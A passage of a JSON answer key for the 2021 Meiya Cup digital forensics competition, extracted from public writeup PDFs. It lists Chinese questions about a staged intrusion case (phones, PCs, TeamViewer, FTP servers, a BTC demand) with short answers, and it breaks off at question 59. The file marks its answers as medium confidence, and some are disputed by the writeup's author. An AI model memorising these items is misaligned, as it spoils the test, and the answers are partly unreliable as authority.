@@ -1,0 +1,2807 @@
+{
+  "source": "mrl64/MeiyaCup-wp",
+  "event": "美亚杯 2021/2022",
+  "description": "Numbered questions and explicit answers extracted from public Meiya Cup writeup PDFs. PDF extraction can have line-break artifacts; use as answer hints rather than authoritative originals.",
+  "question_count": 174,
+  "answered_count": 174,
+  "documents": [
+    {
+      "path": "2021美亚杯资格赛wp.pdf",
+      "event": "美亚杯 2021",
+      "pages": 28,
+      "questions": 62
+    },
+    {
+      "path": "2022美亚团队wp.pdf",
+      "event": "美亚杯 2022",
+      "pages": 62,
+      "questions": 112
+    }
+  ],
+  "questions": [
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第1题",
+      "number": 1,
+      "points": 0,
+      "category": "mobile",
+      "question": "工地主管电话的微信账号是什么？",
+      "answer": "D",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mobile"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第2题",
+      "number": 2,
+      "points": 0,
+      "category": "mixed",
+      "question": "工地主管的隔空投送装置编号是什么？（英文全大写加阿拉伯数字回答）",
+      "answer": "780F624DF099",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第3题",
+      "number": 3,
+      "points": 0,
+      "category": "mobile",
+      "question": "工地主管电话的哪一个应用程序有关于经纬度24.490474 118.110220的记录？",
+      "answer": "Apple Maps",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mobile"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第4题",
+      "number": 4,
+      "points": 0,
+      "category": "mobile",
+      "question": "工地主管的手提电话中下列那些数据正确？",
+      "answer": "AC",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mobile"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第5题",
+      "number": 5,
+      "points": 0,
+      "category": "mobile",
+      "question": "工地主管的电话最常使用的浏览器是什么？（请以英文全大写回答）",
+      "answer": "SAFARI",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mobile"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第6题",
+      "number": 6,
+      "points": 0,
+      "category": "mobile",
+      "question": "工地主管的电话连接过哪一个WIFI？",
+      "answer": "A",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mobile"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第7题",
+      "number": 7,
+      "points": 0,
+      "category": "mixed",
+      "question": "工地主管与 Alex Chan 的 WhatsApp 对话中，曾提及以下哪个 TeamViewer 的用户号码？",
+      "answer": "ACE",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第8题",
+      "number": 8,
+      "points": 0,
+      "category": "mixed",
+      "question": "工地主管的 WhatsApp 中有多少个黑名单的记录？（请以阿拉伯数字回答）",
+      "answer": "0",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第9题",
+      "number": 9,
+      "points": 0,
+      "category": "mobile",
+      "question": "以下哪个蓝牙装置的 UUID 曾连接过工地主管的手机？",
+      "answer": "AB",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mobile"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第10题",
+      "number": 10,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "工地主管计算机的E盘的 Bitlocker 修复密钥标识符是什么（英文大写加阿拉伯数字，不用输入'-'）",
+      "answer": "36EBC18095F741FFBE5B4E56E7AF48B1",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第11题",
+      "number": 11,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "工地主管计算机内的 FTP 程序 FileZilla 的用户名全称是什么？（英文大写加阿拉伯数字回答）",
+      "answer": "ALEX",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第12题",
+      "number": 12,
+      "points": 0,
+      "category": "mixed",
+      "question": "工地主管的 TeamViewer ID 是什么？（请以英语全大写和阿拉伯数字回答）",
+      "answer": "435270306",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第13题",
+      "number": 13,
+      "points": 0,
+      "category": "mixed",
+      "question": "工地主管的 Team Viewer 与哪一个 ID 连接？（请以英语全大写和阿拉伯数字回答）",
+      "answer": "420190768",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第14题",
+      "number": 14,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "工地主管曾用计算机浏览器做搜寻，以下哪一个关键词他曾经搜寻？",
+      "answer": "BC",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第15题",
+      "number": 15,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "工地主管计算机的 Windows 系统的产品标识符是什么？（请以英文全大写及阿拉伯数字回答，不用 输入'-'）",
+      "answer": "003311000000001AA962",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第16题",
+      "number": 16,
+      "points": 0,
+      "category": "mobile",
+      "question": "工地主管曾用计算机使用 WhatsApp，他曾和以下哪个电话号码沟通？",
+      "answer": "85246761157",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mobile"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第17题",
+      "number": 17,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "工地主管的计算机的用户名称是什么？其用户标识符是什么？",
+      "answer": "AF",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第18题",
+      "number": 18,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "工地主管计算机的预设浏览器是什么？",
+      "answer": "A",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第19题",
+      "number": 19,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "工地主管计算机的其中一个分区被人加密，分区内的电子表格 Material3.xlsx 的哈希值（SHA1）是 什么？（请以英文全大写及阿拉伯数字回答，不用输入'-'）",
+      "answer": "40418B21F6C3E4AF306D5EF3B80A776DA72FC1D2",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第20题",
+      "number": 20,
+      "points": 0,
+      "category": "mixed",
+      "question": "路由器的记录中显示以下有哪些 IP 是公司的电子器材？",
+      "answer": "ABCD",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第21题",
+      "number": 21,
+      "points": 0,
+      "category": "server_linux",
+      "question": "路由器的记录中显示公司的计算机下载了FTP软件，该下载网站的 IP 是什么？（以阿拉伯数字回 答，省去'.'符号）",
+      "answer": "491212147",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "server_linux"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第22题",
+      "number": 22,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "路由器的记录中显示公司计算机的资料用 FTP 软件传到了什么 IP 地址及利用端口？",
+      "answer": "AD",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第23题",
+      "number": 23,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "路由器的记录中显示以下哪些关键词是表示公司计算机与外界网络联机？",
+      "answer": "AD",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第24题",
+      "number": 24,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "路由器的记录中显示哪一个 IP 曾以 teamviewer 连接公司计算机？",
+      "answer": "B",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第25题",
+      "number": 25,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "路由器的记录中显示以下哪一个有可能是以 teamviewer 遥控公司计算机的时间？",
+      "answer": "ACE",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第26题",
+      "number": 26,
+      "points": 0,
+      "category": "mixed",
+      "question": "路由器记录中显示有多少器材有可能被入侵？",
+      "answer": "3",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第27题",
+      "number": 27,
+      "points": 0,
+      "category": "mobile",
+      "question": "阿力士 iPhone 12 pro 电话于 2021 年 10 月 21 日，以下哪一张照片可能曾被分享（UTC+8）？",
+      "answer": "AB",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mobile"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第28题",
+      "number": 28,
+      "points": 0,
+      "category": "mobile",
+      "question": "阿力士 iPhone 12 pro 电话中哪一张相片可能曾被修改拍摄时间？",
+      "answer": "D",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mobile"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第29题",
+      "number": 29,
+      "points": 0,
+      "category": "mixed",
+      "question": "阿力士的 iPhone 12 pro 的 GSM 媒体访问控制地址是什么？（英文全大写加阿拉伯数字回答，不用 输入':'）",
+      "answer": "E06D17319206",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第30题",
+      "number": 30,
+      "points": 0,
+      "category": "mixed",
+      "question": "阿力士的 iPhone 12 pro 以什么屏幕密码保护？",
+      "answer": "D",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第31题",
+      "number": 31,
+      "points": 0,
+      "category": "mobile",
+      "question": "阿力士iphone 12 pro内以下哪一张相片是实况相片(live Photos)？",
+      "answer": "ABD",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mobile"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第32题",
+      "number": 32,
+      "points": 0,
+      "category": "mobile",
+      "question": "以下哪一个是阿力士 iphone 12 pro 可能曾经连接的装置名称？",
+      "answer": "A",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mobile"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第33题",
+      "number": 33,
+      "points": 0,
+      "category": "mixed",
+      "question": "接上题，记录连接时间是什么时候（UTC+8）？",
+      "answer": "BC（官方给的BC，我觉得是BD）",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第34题",
+      "number": 34,
+      "points": 0,
+      "category": "mixed",
+      "question": "阿力士 iPhone XR 中在软件 WhatsApp 中工地主管与阿力士的对话中曾提到：[佢叫我俾钱喎， BTC係唔係呢个啊？]。在进行电子数据取证分析后，以下哪一个是有可能关于此对话的正确描述？",
+      "answer": "AB",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第35题",
+      "number": 35,
+      "points": 0,
+      "category": "mixed",
+      "question": "阿力士 iPhone XR 的 WhatsApp 对话中，阿力士曾要求工地主管支付多少个 BTC ? （请以阿拉伯 数字回答）",
+      "answer": "10",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第36题",
+      "number": 36,
+      "points": 0,
+      "category": "mixed",
+      "question": "阿力士 iPhone XR 中 “IMG_0056.HEIC\"的图像与\"5005.JPG”(MD5: 96c48152249536d14eaa80086c92fcb9)\" 看似为同一张相片，在电子数据取证分析下，以下哪样描述 是正确?？",
+      "answer": "BC",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第37题",
+      "number": 37,
+      "points": 0,
+      "category": "mixed",
+      "question": "阿力士 iPhone XR 中相片 IMG_0056.HEIC 提供了什么电子数据取证的信息？",
+      "answer": "AD",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第38题",
+      "number": 38,
+      "points": 0,
+      "category": "mixed",
+      "question": "阿力士iPhone XR中阿力士的电邮账户 Alexc19851016@gmail.com 的密码有可能是什么？",
+      "answer": "C",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第39题",
+      "number": 39,
+      "points": 0,
+      "category": "mixed",
+      "question": "阿力士 iPhone XR 曾经连接 Wifi \"Alex Home\" 的密码是什么?",
+      "answer": "12345678",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第40题",
+      "number": 40,
+      "points": 0,
+      "category": "mixed",
+      "question": "阿力士 iPhone XR 经 iCloud 备份的最后时间是什么？（UTC+8）",
+      "answer": "A",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第41题",
+      "number": 41,
+      "points": 0,
+      "category": "mixed",
+      "question": "阿力士 iPhone XR 中的 iBoot 版本是 iBoot-___？(请以阿拉伯数字回答，不用输入\".\")",
+      "answer": "672312036",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第42题",
+      "number": 42,
+      "points": 0,
+      "category": "mixed",
+      "question": "阿力士 iPhone XR 中的 WhatsApp 群组『团购-新鲜猪肉牛肉-东涌群组-9/30』有以下哪一个成 员？",
+      "answer": "AD",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第43题",
+      "number": 43,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "阿力士的计算机显示曾于 hongkongcard.com 的论坛登记成为会员，以下哪个是他的帐户密码？",
+      "answer": "A",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第44题",
+      "number": 44,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "阿力士的计算机显示阿力士曾用什么方法进入受害者（主管）的计算机？",
+      "answer": "A",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第45题",
+      "number": 45,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "续上题，阿力士最后一次进入受害者（主管）计算机的时间是什么？",
+      "answer": "D",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第46题",
+      "number": 46,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "阿力士的计算机显示他曾经使用 FTP 程序，FTP 的主机 IP 地址是什么？（请以阿拉伯数字作答，省 去\".\"符号）",
+      "answer": "218255242114",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第47题",
+      "number": 47,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "阿力士的计算机显示于2021年9月至2021年11月期间，计算机曾被登入过多少次？（请以阿拉伯数 字回答）",
+      "answer": "30",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第48题",
+      "number": 48,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "阿力士计算机所安装的 Microsoft Office 2007 是以下哪一个版本？（请以阿拉伯数字作答，省 去\".\"符号）",
+      "answer": "12045181014",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第49题",
+      "number": 49,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "以下是阿力士计算机中的 Basic data partition (EFI 3) 的 Volume ID ？（请以英文全大写及阿拉 伯数字回答）",
+      "answer": "94C44CA5C44C8B84",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第50题",
+      "number": 50,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "阿力士计算机的 Window product ID 是什么？（请以英文全大写及阿拉伯数字回答，不用输入\"- \"）",
+      "answer": "003311000000001AA411",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第51题",
+      "number": 51,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "阿力士计算机曾经下载一张猴子的图片，以下哪一项描述正确？",
+      "answer": "A",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第52题",
+      "number": 52,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "阿力士计算机所安装的 Microsoft Office 2007 的密钥是甚么？（请以英文全大写及阿拉伯数字回 答，不用输入\"-\"）",
+      "answer": "V77WQRPVP67MTPGWH3G9D44MJ",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第53题",
+      "number": 53,
+      "points": 0,
+      "category": "server_linux",
+      "question": "阿力士 FTP 服务器用户使用命令行安装了什么程序？",
+      "answer": "A",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "server_linux"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第54题",
+      "number": 54,
+      "points": 0,
+      "category": "server_linux",
+      "question": "以下哪些档案于阿力士 FTP 服务器曾重复出现？",
+      "answer": "DEF",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "server_linux"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第55题",
+      "number": 55,
+      "points": 0,
+      "category": "server_linux",
+      "question": "在阿力士FTP服务器中，文件夹__曾被用户变更了访问权限（请以英文全大写及阿拉伯数字回答）",
+      "answer": "DANGEROUSPROJECT",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "server_linux"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第56题",
+      "number": 56,
+      "points": 0,
+      "category": "server_linux",
+      "question": "在阿力士FTP 服务器建设后，有___个额外用户被加入？（请以阿拉伯数字回答）",
+      "answer": "1",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "server_linux"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第57题",
+      "number": 57,
+      "points": 0,
+      "category": "server_linux",
+      "question": "根据阿力士FTP服务器设定显示，此服务器是以___方式连接网络，且是一个____网络状态",
+      "answer": "C",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "server_linux"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第58题",
+      "number": 58,
+      "points": 0,
+      "category": "server_linux",
+      "question": "阿力士FTP 服务器设定最多使用者数目是___(请以阿拉伯数字回答)",
+      "answer": "50（答案给的是5，但我觉得应该是50）",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "server_linux"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第59题",
+      "number": 59,
+      "points": 0,
+      "category": "server_linux",
+      "question": "阿力士FTP服务器使用Docker安装了一个FTP程序为_____。(例如 space docker /1.1，请输入 spacedocker/1.1，不要输入空格)",
+      "answer": "stilliard/pure-ftpd",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
